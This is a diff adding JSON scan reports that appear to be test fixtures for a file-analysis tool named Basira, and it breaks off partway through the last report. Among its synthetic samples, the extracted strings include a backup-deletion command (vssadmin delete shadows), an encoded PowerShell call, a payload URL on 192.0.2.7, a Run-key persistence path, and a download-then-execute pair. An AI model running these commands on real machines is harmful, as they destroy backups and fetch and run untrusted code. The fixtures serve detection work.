@@ -1,0 +1,1681 @@
+[
+  {
+    "schema_version": "basira.report/1",
+    "notes": [],
+    "file": {
+      "name": "plain.exe",
+      "path": null,
+      "size": 2048,
+      "analyzed_bytes": 2048,
+      "truncated": false,
+      "entropy": 0.266
+    },
+    "identity": {
+      "format": "pe32_plus",
+      "description": "Windows 64-bit program (x64)",
+      "magic": "4d5a0000000000000000000000000000",
+      "mime": "application/vnd.microsoft.portable-executable",
+      "arch": "x64",
+      "is_dotnet": false,
+      "is_electron": false,
+      "is_pyinstaller": false,
+      "built_with": [],
+      "installer": null
+    },
+    "hashes": {
+      "md5": "03b52d94f5a64fea9fa6dfc0b59035b4",
+      "sha1": "76a29b8efd0b67ae6575191ec42160c60848959e",
+      "sha256": "ad2299344b634dd4f4927e2bd4ee1380d4a085f7758db27f33d00ec8a25267d2",
+      "tlsh": "T11D411223835444F3C409033C43C318063F752870E3C342010695011A18163403C75E00"
+    },
+    "structure": {
+      "kind": "pe32+",
+      "arch": "x64",
+      "is_library": false,
+      "entry_point": 4096,
+      "image_base": 5368709120,
+      "timestamp": 1704067200,
+      "timestamp_utc": "2024-01-01T00:00:00Z",
+      "sections": [
+        {
+          "name": ".text",
+          "virtual_address": 4096,
+          "virtual_size": 512,
+          "file_offset": 1024,
+          "file_size": 512,
+          "entropy": 0.02,
+          "permissions": "r-x"
+        },
+        {
+          "name": ".rdata",
+          "virtual_address": 8192,
+          "virtual_size": 512,
+          "file_offset": 1536,
+          "file_size": 512,
+          "entropy": 0.0,
+          "permissions": "r--"
+        }
+      ],
+      "libraries": [],
+      "imports": {
+        "total": 0,
+        "groups": {}
+      },
+      "exports": {
+        "total": 0,
+        "names": []
+      },
+      "resources": {
+        "total": 0,
+        "by_type": {}
+      },
+      "version_info": {},
+      "overlay": null,
+      "authenticode": false,
+      "is_dotnet": false,
+      "interface": "terminal",
+      "warnings": []
+    },
+    "signature": null,
+    "strings": {
+      "found": 2,
+      "capped": false,
+      "counts": {
+        "other": 2
+      },
+      "items": [
+        {
+          "offset": 392,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": ".text"
+        },
+        {
+          "offset": 431,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 7,
+          "text": "`.rdata"
+        }
+      ]
+    },
+    "yara": {
+      "status": "no_rules",
+      "error": null,
+      "rules_loaded": 0,
+      "skipped": [],
+      "matches": []
+    },
+    "apk": null,
+    "tools": [],
+    "score": {
+      "value": 3,
+      "level": "low",
+      "reasons": [
+        {
+          "id": "no_signature",
+          "points": 3,
+          "text": "It carries no digital signature inside the file, so the file alone doesn't say who made it. Many small tools and Windows's own files are like this."
+        }
+      ]
+    }
+  },
+  {
+    "schema_version": "basira.report/1",
+    "notes": [
+      "It has 5000 bytes of extra data after the program itself. Installers do this often."
+    ],
+    "file": {
+      "name": "busy.pdf.exe",
+      "path": null,
+      "size": 7048,
+      "analyzed_bytes": 7048,
+      "truncated": false,
+      "entropy": 6.82
+    },
+    "identity": {
+      "format": "pe32_plus",
+      "description": "Windows 64-bit program (x64)",
+      "magic": "4d5a0000000000000000000000000000",
+      "mime": "application/vnd.microsoft.portable-executable",
+      "arch": "x64",
+      "is_dotnet": false,
+      "is_electron": false,
+      "is_pyinstaller": false,
+      "built_with": [],
+      "installer": null
+    },
+    "hashes": {
+      "md5": "55db7c632e2b2b59fb5178ec836bcc69",
+      "sha1": "4b3bcb3af0eac42f62556606e63a3d5aadca6790",
+      "sha256": "0798395c04aef6fb5d24240b96d61a6029802561bd96b4790da96decaf4b0ea4",
+      "tlsh": "T1A8E18E7842366B32E0571BBD694389C5DDF36230A2858F4F8B93A611BC04B60D2237F5"
+    },
+    "structure": {
+      "kind": "pe32+",
+      "arch": "x64",
+      "is_library": false,
+      "entry_point": 4096,
+      "image_base": 5368709120,
+      "timestamp": 1704067200,
+      "timestamp_utc": "2024-01-01T00:00:00Z",
+      "sections": [
+        {
+          "name": ".text",
+          "virtual_address": 4096,
+          "virtual_size": 512,
+          "file_offset": 1024,
+          "file_size": 512,
+          "entropy": 2.558,
+          "permissions": "rwx"
+        },
+        {
+          "name": ".rdata",
+          "virtual_address": 8192,
+          "virtual_size": 512,
+          "file_offset": 1536,
+          "file_size": 512,
+          "entropy": 2.39,
+          "permissions": "r--"
+        }
+      ],
+      "libraries": [
+        "KERNEL32.dll",
+        "USER32.dll"
+      ],
+      "imports": {
+        "total": 6,
+        "groups": {
+          "process_injection": [
+            "KERNEL32.dll!OpenProcess",
+            "KERNEL32.dll!VirtualAllocEx",
+            "KERNEL32.dll!WriteProcessMemory",
+            "KERNEL32.dll!CreateRemoteThread"
+          ],
+          "anti_debug": [
+            "KERNEL32.dll!IsDebuggerPresent"
+          ],
+          "other": [
+            "USER32.dll!GetAsyncKeyState"
+          ]
+        }
+      },
+      "exports": {
+        "total": 0,
+        "names": []
+      },
+      "resources": {
+        "total": 0,
+        "by_type": {}
+      },
+      "version_info": {},
+      "overlay": {
+        "offset": 2048,
+        "size": 5000,
+        "entropy": 7.963
+      },
+      "authenticode": false,
+      "is_dotnet": false,
+      "interface": "terminal",
+      "warnings": []
+    },
+    "signature": null,
+    "strings": {
+      "found": 33,
+      "capped": false,
+      "counts": {
+        "command": 2,
+        "url": 1,
+        "email": 1,
+        "registry_key": 1,
+        "file_path": 2,
+        "other": 26
+      },
+      "items": [
+        {
+          "offset": 1047,
+          "encoding": "ascii",
+          "kind": "command",
+          "length": 35,
+          "text": "vssadmin delete shadows /all /quiet"
+        },
+        {
+          "offset": 1083,
+          "encoding": "ascii",
+          "kind": "command",
+          "length": 24,
+          "text": "powershell -enc SQBFAFgA"
+        },
+        {
+          "offset": 1024,
+          "encoding": "ascii",
+          "kind": "url",
+          "length": 22,
+          "text": "http://192.0.2.7/a.exe"
+        },
+        {
+          "offset": 1108,
+          "encoding": "ascii",
+          "kind": "email",
+          "length": 19,
+          "text": "someone@example.org"
+        },
+        {
+          "offset": 1128,
+          "encoding": "ascii",
+          "kind": "registry_key",
+          "length": 63,
+          "text": "HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run"
+        },
+        {
+          "offset": 1808,
+          "encoding": "ascii",
+          "kind": "file_path",
+          "length": 12,
+          "text": "KERNEL32.dll"
+        },
+        {
+          "offset": 1880,
+          "encoding": "ascii",
+          "kind": "file_path",
+          "length": 10,
+          "text": "USER32.dll"
+        },
+        {
+          "offset": 1602,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 11,
+          "text": "OpenProcess"
+        },
+        {
+          "offset": 1618,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 14,
+          "text": "VirtualAllocEx"
+        },
+        {
+          "offset": 1642,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 18,
+          "text": "WriteProcessMemory"
+        },
+        {
+          "offset": 1666,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 18,
+          "text": "CreateRemoteThread"
+        },
+        {
+          "offset": 1690,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 17,
+          "text": "IsDebuggerPresent"
+        },
+        {
+          "offset": 1826,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 16,
+          "text": "GetAsyncKeyState"
+        },
+        {
+          "offset": 5033,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "dmXMO"
+        },
+        {
+          "offset": 432,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": ".rdata"
+        },
+        {
+          "offset": 2229,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 7,
+          "text": "sLU-ock"
+        },
+        {
+          "offset": 3893,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "E=NsZq"
+        },
+        {
+          "offset": 392,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": ".text"
+        },
+        {
+          "offset": 5335,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "EM6m2"
+        },
+        {
+          "offset": 5454,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "/o,lg"
+        },
+        {
+          "offset": 5278,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "m@Sgs"
+        },
+        {
+          "offset": 6650,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "zW<Fk"
+        },
+        {
+          "offset": 5804,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "f`_RB"
+        },
+        {
+          "offset": 6882,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "tb)L~"
+        },
+        {
+          "offset": 5507,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 8,
+          "text": "j~\t+*d<H"
+        },
+        {
+          "offset": 6350,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "{Q\\5K"
+        },
+        {
+          "offset": 3737,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "|dm%n"
+        },
+        {
+          "offset": 4474,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "*.]}I6"
+        },
+        {
+          "offset": 6793,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": ">kv+N"
+        },
+        {
+          "offset": 3673,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "-4y>[s"
+        },
+        {
+          "offset": 5674,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "4]Z3c<"
+        },
+        {
+          "offset": 4070,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "/P#92|"
+        },
+        {
+          "offset": 3204,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "{[$[@."
+        }
+      ]
+    },
+    "yara": {
+      "status": "no_rules",
+      "error": null,
+      "rules_loaded": 0,
+      "skipped": [],
+      "matches": []
+    },
+    "apk": null,
+    "tools": [],
+    "score": {
+      "value": 100,
+      "level": "high",
+      "reasons": [
+        {
+          "id": "deletes_backups",
+          "points": 35,
+          "text": "It contains a command that deletes Windows backups, which ransomware does before locking files."
+        },
+        {
+          "id": "double_extension",
+          "points": 25,
+          "text": "Its name has two endings (.pdf.exe), a trick that makes a program look like a document."
+        },
+        {
+          "id": "code_injection",
+          "points": 25,
+          "text": "It can write code into another running program and start it there, a trick malware uses to hide. Debuggers and some security tools do it too."
+        },
+        {
+          "id": "encoded_powershell",
+          "points": 25,
+          "text": "It contains a PowerShell command with hidden (encoded) contents, a common way to disguise what will run."
+        },
+        {
+          "id": "writable_code",
+          "points": 10,
+          "text": "The section \".text\" can be changed and run at the same time, which lets a program rewrite its own code."
+        },
+        {
+          "id": "bare_ip_link",
+          "points": 10,
+          "text": "It contains a web link straight to the number 192.0.2.7 instead of a site name, which honest sites rarely need."
+        },
+        {
+          "id": "no_signature",
+          "points": 3,
+          "text": "It carries no digital signature inside the file, so the file alone doesn't say who made it. Many small tools and Windows's own files are like this."
+        }
+      ]
+    }
+  },
+  {
+    "schema_version": "basira.report/1",
+    "notes": [
+      "It carries a digital signature. Basira could not ask Windows whether it is valid.",
+      "Nothing suspicious was found. That is a good sign, not a guarantee."
+    ],
+    "file": {
+      "name": "signed.dll",
+      "path": null,
+      "size": 2064,
+      "analyzed_bytes": 2064,
+      "truncated": false,
+      "entropy": 0.332
+    },
+    "identity": {
+      "format": "pe32_plus",
+      "description": "Windows 64-bit program (x64)",
+      "magic": "4d5a0000000000000000000000000000",
+      "mime": "application/vnd.microsoft.portable-executable",
+      "arch": "x64",
+      "is_dotnet": false,
+      "is_electron": false,
+      "is_pyinstaller": false,
+      "built_with": [],
+      "installer": null
+    },
+    "hashes": {
+      "md5": "2025b758193ac0ea3619991a3c98790c",
+      "sha1": "b1c525eece6dd2bc59d7931a36e3bf54542ae1d8",
+      "sha256": "73304d3f04768bc5751339d876fac330b970478c173501421de7f9981d0027fe",
+      "tlsh": "T1FD411227835444F3C82D07BC43C3190A3F753CF0E7D343010695011A18163403E75E20"
+    },
+    "structure": {
+      "kind": "pe32+",
+      "arch": "x64",
+      "is_library": false,
+      "entry_point": 4096,
+      "image_base": 5368709120,
+      "timestamp": 1704067200,
+      "timestamp_utc": "2024-01-01T00:00:00Z",
+      "sections": [
+        {
+          "name": ".text",
+          "virtual_address": 4096,
+          "virtual_size": 512,
+          "file_offset": 1024,
+          "file_size": 512,
+          "entropy": 0.02,
+          "permissions": "r-x"
+        },
+        {
+          "name": ".rdata",
+          "virtual_address": 8192,
+          "virtual_size": 512,
+          "file_offset": 1536,
+          "file_size": 512,
+          "entropy": 0.0,
+          "permissions": "r--"
+        }
+      ],
+      "libraries": [],
+      "imports": {
+        "total": 0,
+        "groups": {}
+      },
+      "exports": {
+        "total": 0,
+        "names": []
+      },
+      "resources": {
+        "total": 0,
+        "by_type": {}
+      },
+      "version_info": {},
+      "overlay": null,
+      "authenticode": true,
+      "is_dotnet": false,
+      "interface": "terminal",
+      "warnings": []
+    },
+    "signature": null,
+    "strings": {
+      "found": 3,
+      "capped": false,
+      "counts": {
+        "other": 3
+      },
+      "items": [
+        {
+          "offset": 2056,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 8,
+          "text": "fakesig!"
+        },
+        {
+          "offset": 392,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": ".text"
+        },
+        {
+          "offset": 431,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 7,
+          "text": "`.rdata"
+        }
+      ]
+    },
+    "yara": {
+      "status": "no_rules",
+      "error": null,
+      "rules_loaded": 0,
+      "skipped": [],
+      "matches": []
+    },
+    "apk": null,
+    "tools": [],
+    "score": {
+      "value": 0,
+      "level": "low",
+      "reasons": []
+    }
+  },
+  {
+    "schema_version": "basira.report/1",
+    "notes": [
+      "Nothing suspicious was found. That is a good sign, not a guarantee."
+    ],
+    "file": {
+      "name": "tool",
+      "path": null,
+      "size": 344,
+      "analyzed_bytes": 344,
+      "truncated": false,
+      "entropy": 1.379
+    },
+    "identity": {
+      "format": "elf",
+      "description": "Linux program (x64)",
+      "magic": "7f454c46020101000000000000000000",
+      "mime": "application/x-executable",
+      "arch": "x64",
+      "is_dotnet": false,
+      "is_electron": false,
+      "is_pyinstaller": false,
+      "built_with": [],
+      "installer": null
+    },
+    "hashes": {
+      "md5": "80cbdb4cc61d7bb351ad2010544902cf",
+      "sha1": "3d7c3d4983e9cd862789a681c113fb9cf3d8f6f9",
+      "sha256": "5c968e3a408e9d74dc99ff6c6a3db53cd2d3826c9088903d7a30fd4aa64a5016",
+      "tlsh": "T18BE0125B0F5BCEC2F460023056030B340EB3407256210242CB301D184C233863D8D8B0"
+    },
+    "structure": {
+      "kind": "elf",
+      "arch": "x64",
+      "is_library": false,
+      "entry_point": 4194424,
+      "image_base": null,
+      "timestamp": null,
+      "timestamp_utc": null,
+      "sections": [
+        {
+          "name": ".text",
+          "virtual_address": 4194424,
+          "virtual_size": 8,
+          "file_offset": 120,
+          "file_size": 8,
+          "entropy": 0.0,
+          "permissions": "r-x"
+        },
+        {
+          "name": ".shstrtab",
+          "virtual_address": 0,
+          "virtual_size": 17,
+          "file_offset": 128,
+          "file_size": 17,
+          "entropy": 3.102,
+          "permissions": "---"
+        }
+      ],
+      "libraries": [],
+      "imports": {
+        "total": 0,
+        "groups": {}
+      },
+      "exports": {
+        "total": 0,
+        "names": []
+      },
+      "resources": {
+        "total": 0,
+        "by_type": {}
+      },
+      "version_info": {},
+      "overlay": null,
+      "authenticode": null,
+      "is_dotnet": false,
+      "interface": null,
+      "warnings": []
+    },
+    "signature": null,
+    "strings": {
+      "found": 2,
+      "capped": false,
+      "counts": {
+        "other": 2
+      },
+      "items": [
+        {
+          "offset": 135,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 9,
+          "text": ".shstrtab"
+        },
+        {
+          "offset": 129,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": ".text"
+        }
+      ]
+    },
+    "yara": {
+      "status": "no_rules",
+      "error": null,
+      "rules_loaded": 0,
+      "skipped": [],
+      "matches": []
+    },
+    "apk": null,
+    "tools": [],
+    "score": {
+      "value": 0,
+      "level": "low",
+      "reasons": []
+    }
+  },
+  {
+    "schema_version": "basira.report/1",
+    "notes": [
+      "Nothing suspicious was found. That is a good sign, not a guarantee."
+    ],
+    "file": {
+      "name": "tool-mac",
+      "path": null,
+      "size": 32,
+      "analyzed_bytes": 32,
+      "truncated": false,
+      "entropy": 1.372
+    },
+    "identity": {
+      "format": "mach_o",
+      "description": "macOS program (arm64)",
+      "magic": "cffaedfe0c0000010000000002000000",
+      "mime": "application/x-mach-binary",
+      "arch": "arm64",
+      "is_dotnet": false,
+      "is_electron": false,
+      "is_pyinstaller": false,
+      "built_with": [],
+      "installer": null
+    },
+    "hashes": {
+      "md5": "8e6bfc2af98b1e2994ad08bf16505c93",
+      "sha1": "0e75689240a69dd78aec028e4938f51683cf05e6",
+      "sha256": "79e4214b770ec982f202b553b1f70eaa9f1888135d7d4a341d378153fe193e6d",
+      "tlsh": null
+    },
+    "structure": {
+      "kind": "mach-o",
+      "arch": "arm64",
+      "is_library": false,
+      "entry_point": 0,
+      "image_base": null,
+      "timestamp": null,
+      "timestamp_utc": null,
+      "sections": [],
+      "libraries": [],
+      "imports": {
+        "total": 0,
+        "groups": {}
+      },
+      "exports": {
+        "total": 0,
+        "names": []
+      },
+      "resources": {
+        "total": 0,
+        "by_type": {}
+      },
+      "version_info": {},
+      "overlay": null,
+      "authenticode": null,
+      "is_dotnet": false,
+      "interface": null,
+      "warnings": []
+    },
+    "signature": null,
+    "strings": {
+      "found": 0,
+      "capped": false,
+      "counts": {},
+      "items": []
+    },
+    "yara": {
+      "status": "no_rules",
+      "error": null,
+      "rules_loaded": 0,
+      "skipped": [],
+      "matches": []
+    },
+    "apk": null,
+    "tools": [],
+    "score": {
+      "value": 0,
+      "level": "low",
+      "reasons": []
+    }
+  },
+  {
+    "schema_version": "basira.report/1",
+    "notes": [],
+    "file": {
+      "name": "run.ps1",
+      "path": null,
+      "size": 67,
+      "analyzed_bytes": 67,
+      "truncated": false,
+      "entropy": 4.685
+    },
+    "identity": {
+      "format": "script",
+      "description": "PowerShell script",
+      "magic": "496e766f6b652d576562526571756573",
+      "mime": null,
+      "arch": null,
+      "is_dotnet": false,
+      "is_electron": false,
+      "is_pyinstaller": false,
+      "built_with": [],
+      "installer": null
+    },
+    "hashes": {
+      "md5": "c998c5eef6772530d0ab20b8d0a3c145",
+      "sha1": "7b3802c8e1448f49b0095bd535664f1849b34d9a",
+      "sha256": "634f93972cac81ab9f4b643bd4e7146237b6036e32b30237ff101ebf8ba865dd",
+      "tlsh": "T13EA02203020C0A28838000822808AB0BC822C88028EE08F20FCC0000882332320828C8"
+    },
+    "structure": null,
+    "signature": null,
+    "strings": {
+      "found": 2,
+      "capped": false,
+      "counts": {
+        "command": 1,
+        "other": 1
+      },
+      "items": [
+        {
+          "offset": 0,
+          "encoding": "ascii",
+          "kind": "command",
+          "length": 50,
+          "text": "Invoke-WebRequest https://example.org/x -OutFile x"
+        },
+        {
+          "offset": 51,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 15,
+          "text": "Start-Process x"
+        }
+      ]
+    },
+    "yara": {
+      "status": "no_rules",
+      "error": null,
+      "rules_loaded": 0,
+      "skipped": [],
+      "matches": []
+    },
+    "apk": null,
+    "tools": [],
+    "score": {
+      "value": 15,
+      "level": "low",
+      "reasons": [
+        {
+          "id": "download_command",
+          "points": 15,
+          "text": "It contains a command that downloads more content from the internet."
+        }
+      ]
+    }
+  },
+  {
+    "schema_version": "basira.report/1",
+    "notes": [
+      "Nothing suspicious was found. That is a good sign, not a guarantee."
+    ],
+    "file": {
+      "name": "notes.txt",
+      "path": null,
+      "size": 36,
+      "analyzed_bytes": 36,
+      "truncated": false,
+      "entropy": 4.337
+    },
+    "identity": {
+      "format": "text",
+      "description": "Text file",
+      "magic": "4a75737420612066657720776f726473",
+      "mime": null,
+      "arch": null,
+      "is_dotnet": false,
+      "is_electron": false,
+      "is_pyinstaller": false,
+      "built_with": [],
+      "installer": null
+    },
+    "hashes": {
+      "md5": "0be005f78e0405de9d16ac223ec9b9b4",
+      "sha1": "74ac374c8c0ae82b36a62f549f5a72e3ac969c97",
+      "sha256": "89c575a0ce5e4ee2d7b3c2c040b2d75d4dfe66d1d8e0210706834ae5ac429463",
+      "tlsh": null
+    },
+    "structure": null,
+    "signature": null,
+    "strings": {
+      "found": 1,
+      "capped": false,
+      "counts": {
+        "other": 1
+      },
+      "items": [
+        {
+          "offset": 0,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 17,
+          "text": "Just a few words."
+        }
+      ]
+    },
+    "yara": {
+      "status": "no_rules",
+      "error": null,
+      "rules_loaded": 0,
+      "skipped": [],
+      "matches": []
+    },
+    "apk": null,
+    "tools": [],
+    "score": {
+      "value": 0,
+      "level": "low",
+      "reasons": []
+    }
+  },
+  {
+    "schema_version": "basira.report/1",
+    "notes": [],
+    "file": {
+      "name": "picture.jpg",
+      "path": null,
+      "size": 2048,
+      "analyzed_bytes": 2048,
+      "truncated": false,
+      "entropy": 0.266
+    },
+    "identity": {
+      "format": "pe32_plus",
+      "description": "Windows 64-bit program (x64)",
+      "magic": "4d5a0000000000000000000000000000",
+      "mime": "application/vnd.microsoft.portable-executable",
+      "arch": "x64",
+      "is_dotnet": false,
+      "is_electron": false,
+      "is_pyinstaller": false,
+      "built_with": [],
+      "installer": null
+    },
+    "hashes": {
+      "md5": "03b52d94f5a64fea9fa6dfc0b59035b4",
+      "sha1": "76a29b8efd0b67ae6575191ec42160c60848959e",
+      "sha256": "ad2299344b634dd4f4927e2bd4ee1380d4a085f7758db27f33d00ec8a25267d2",
+      "tlsh": "T11D411223835444F3C409033C43C318063F752870E3C342010695011A18163403C75E00"
+    },
+    "structure": {
+      "kind": "pe32+",
+      "arch": "x64",
+      "is_library": false,
+      "entry_point": 4096,
+      "image_base": 5368709120,
+      "timestamp": 1704067200,
+      "timestamp_utc": "2024-01-01T00:00:00Z",
+      "sections": [
+        {
+          "name": ".text",
+          "virtual_address": 4096,
+          "virtual_size": 512,
+          "file_offset": 1024,
+          "file_size": 512,
+          "entropy": 0.02,
+          "permissions": "r-x"
+        },
+        {
+          "name": ".rdata",
+          "virtual_address": 8192,
+          "virtual_size": 512,
+          "file_offset": 1536,
+          "file_size": 512,
+          "entropy": 0.0,
+          "permissions": "r--"
+        }
+      ],
+      "libraries": [],
+      "imports": {
+        "total": 0,
+        "groups": {}
+      },
+      "exports": {
+        "total": 0,
+        "names": []
+      },
+      "resources": {
+        "total": 0,
+        "by_type": {}
+      },
+      "version_info": {},
+      "overlay": null,
+      "authenticode": false,
+      "is_dotnet": false,
+      "interface": "terminal",
+      "warnings": []
+    },
+    "signature": null,
+    "strings": {
+      "found": 2,
+      "capped": false,
+      "counts": {
+        "other": 2
+      },
+      "items": [
+        {
+          "offset": 392,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": ".text"
+        },
+        {
+          "offset": 431,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 7,
+          "text": "`.rdata"
+        }
+      ]
+    },
+    "yara": {
+      "status": "no_rules",
+      "error": null,
+      "rules_loaded": 0,
+      "skipped": [],
+      "matches": []
+    },
+    "apk": null,
+    "tools": [],
+    "score": {
+      "value": 38,
+      "level": "medium",
+      "reasons": [
+        {
+          "id": "disguised_type",
+          "points": 35,
+          "text": "It is a program, but its name ends in .jpg so it looks like a harmless file."
+        },
+        {
+          "id": "no_signature",
+          "points": 3,
+          "text": "It carries no digital signature inside the file, so the file alone doesn't say who made it. Many small tools and Windows's own files are like this."
+        }
+      ]
+    }
+  },
+  {
+    "schema_version": "basira.report/1",
+    "notes": [
+      "Nothing suspicious was found. That is a good sign, not a guarantee."
+    ],
+    "file": {
+      "name": "random.bin",
+      "path": null,
+      "size": 20000,
+      "analyzed_bytes": 20000,
+      "truncated": false,
+      "entropy": 7.991
+    },
+    "identity": {
+      "format": "other",
+      "description": "Unknown file type",
+      "magic": "a5a3c498884d1d29a711f8f8a015c669",
+      "mime": null,
+      "arch": null,
+      "is_dotnet": false,
+      "is_electron": false,
+      "is_pyinstaller": false,
+      "built_with": [],
+      "installer": null
+    },
+    "hashes": {
+      "md5": "60afcc3c659e45ad262db09556009a9a",
+      "sha1": "3dfd4e6cd93020ecc9fd6e7a7a6330dfd889147b",
+      "sha256": "6a9e3d977507be477fadff260f0b22f8b275029d76efe6188ae2c3d8e4e737b1",
+      "tlsh": "T1E692E0FCEED3660BE1A58504744223E632CF112C5D840BCF9BE2924A6C92F21D536DD2"
+    },
+    "structure": null,
+    "signature": null,
+    "strings": {
+      "found": 73,
+      "capped": false,
+      "counts": {
+        "other": 73
+      },
+      "items": [
+        {
+          "offset": 11980,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 8,
+          "text": "-biw[Qyt"
+        },
+        {
+          "offset": 2985,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "dmXMO"
+        },
+        {
+          "offset": 181,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 7,
+          "text": "sLU-ock"
+        },
+        {
+          "offset": 1845,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "E=NsZq"
+        },
+        {
+          "offset": 8322,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "3YTAf"
+        },
+        {
+          "offset": 10254,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "kBoW5"
+        },
+        {
+          "offset": 12521,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "yau>U"
+        },
+        {
+          "offset": 17637,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "uaXN;"
+        },
+        {
+          "offset": 8043,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": ",#UTgr"
+        },
+        {
+          "offset": 3287,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "EM6m2"
+        },
+        {
+          "offset": 3406,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "/o,lg"
+        },
+        {
+          "offset": 5782,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "'Fo*d"
+        },
+        {
+          "offset": 7151,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "lA.j-"
+        },
+        {
+          "offset": 10409,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "?KF U"
+        },
+        {
+          "offset": 16223,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "0Yol#"
+        },
+        {
+          "offset": 16722,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": ",Xf7O"
+        },
+        {
+          "offset": 16892,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "et)D?"
+        },
+        {
+          "offset": 18760,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "8PN!i"
+        },
+        {
+          "offset": 19828,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "(_EMj"
+        },
+        {
+          "offset": 7637,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "8iM`0J"
+        },
+        {
+          "offset": 7726,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 10,
+          "text": "|kaE%>4yf}"
+        },
+        {
+          "offset": 8849,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": ":U(+yE"
+        },
+        {
+          "offset": 15815,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": ":\tI im"
+        },
+        {
+          "offset": 5451,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "G9qQQL"
+        },
+        {
+          "offset": 9435,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "w(JzLh"
+        },
+        {
+          "offset": 3230,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "m@Sgs"
+        },
+        {
+          "offset": 4602,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "zW<Fk"
+        },
+        {
+          "offset": 8500,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "O \"h_"
+        },
+        {
+          "offset": 9347,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "CF4NM"
+        },
+        {
+          "offset": 9836,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "o.?5e7"
+        },
+        {
+          "offset": 10291,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "I'!)Q"
+        },
+        {
+          "offset": 14228,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "RJ<rt"
+        },
+        {
+          "offset": 16316,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "W1o:0"
+        },
+        {
+          "offset": 8103,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 6,
+          "text": "FB=lV1"
+        },
+        {
+          "offset": 3756,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "f`_RB"
+        },
+        {
+          "offset": 4834,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "tb)L~"
+        },
+        {
+          "offset": 16698,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "M_~TK"
+        },
+        {
+          "offset": 18457,
+          "encoding": "ascii",
+          "kind": "other",
+          "length": 5,
+          "text": "4]Gyq"
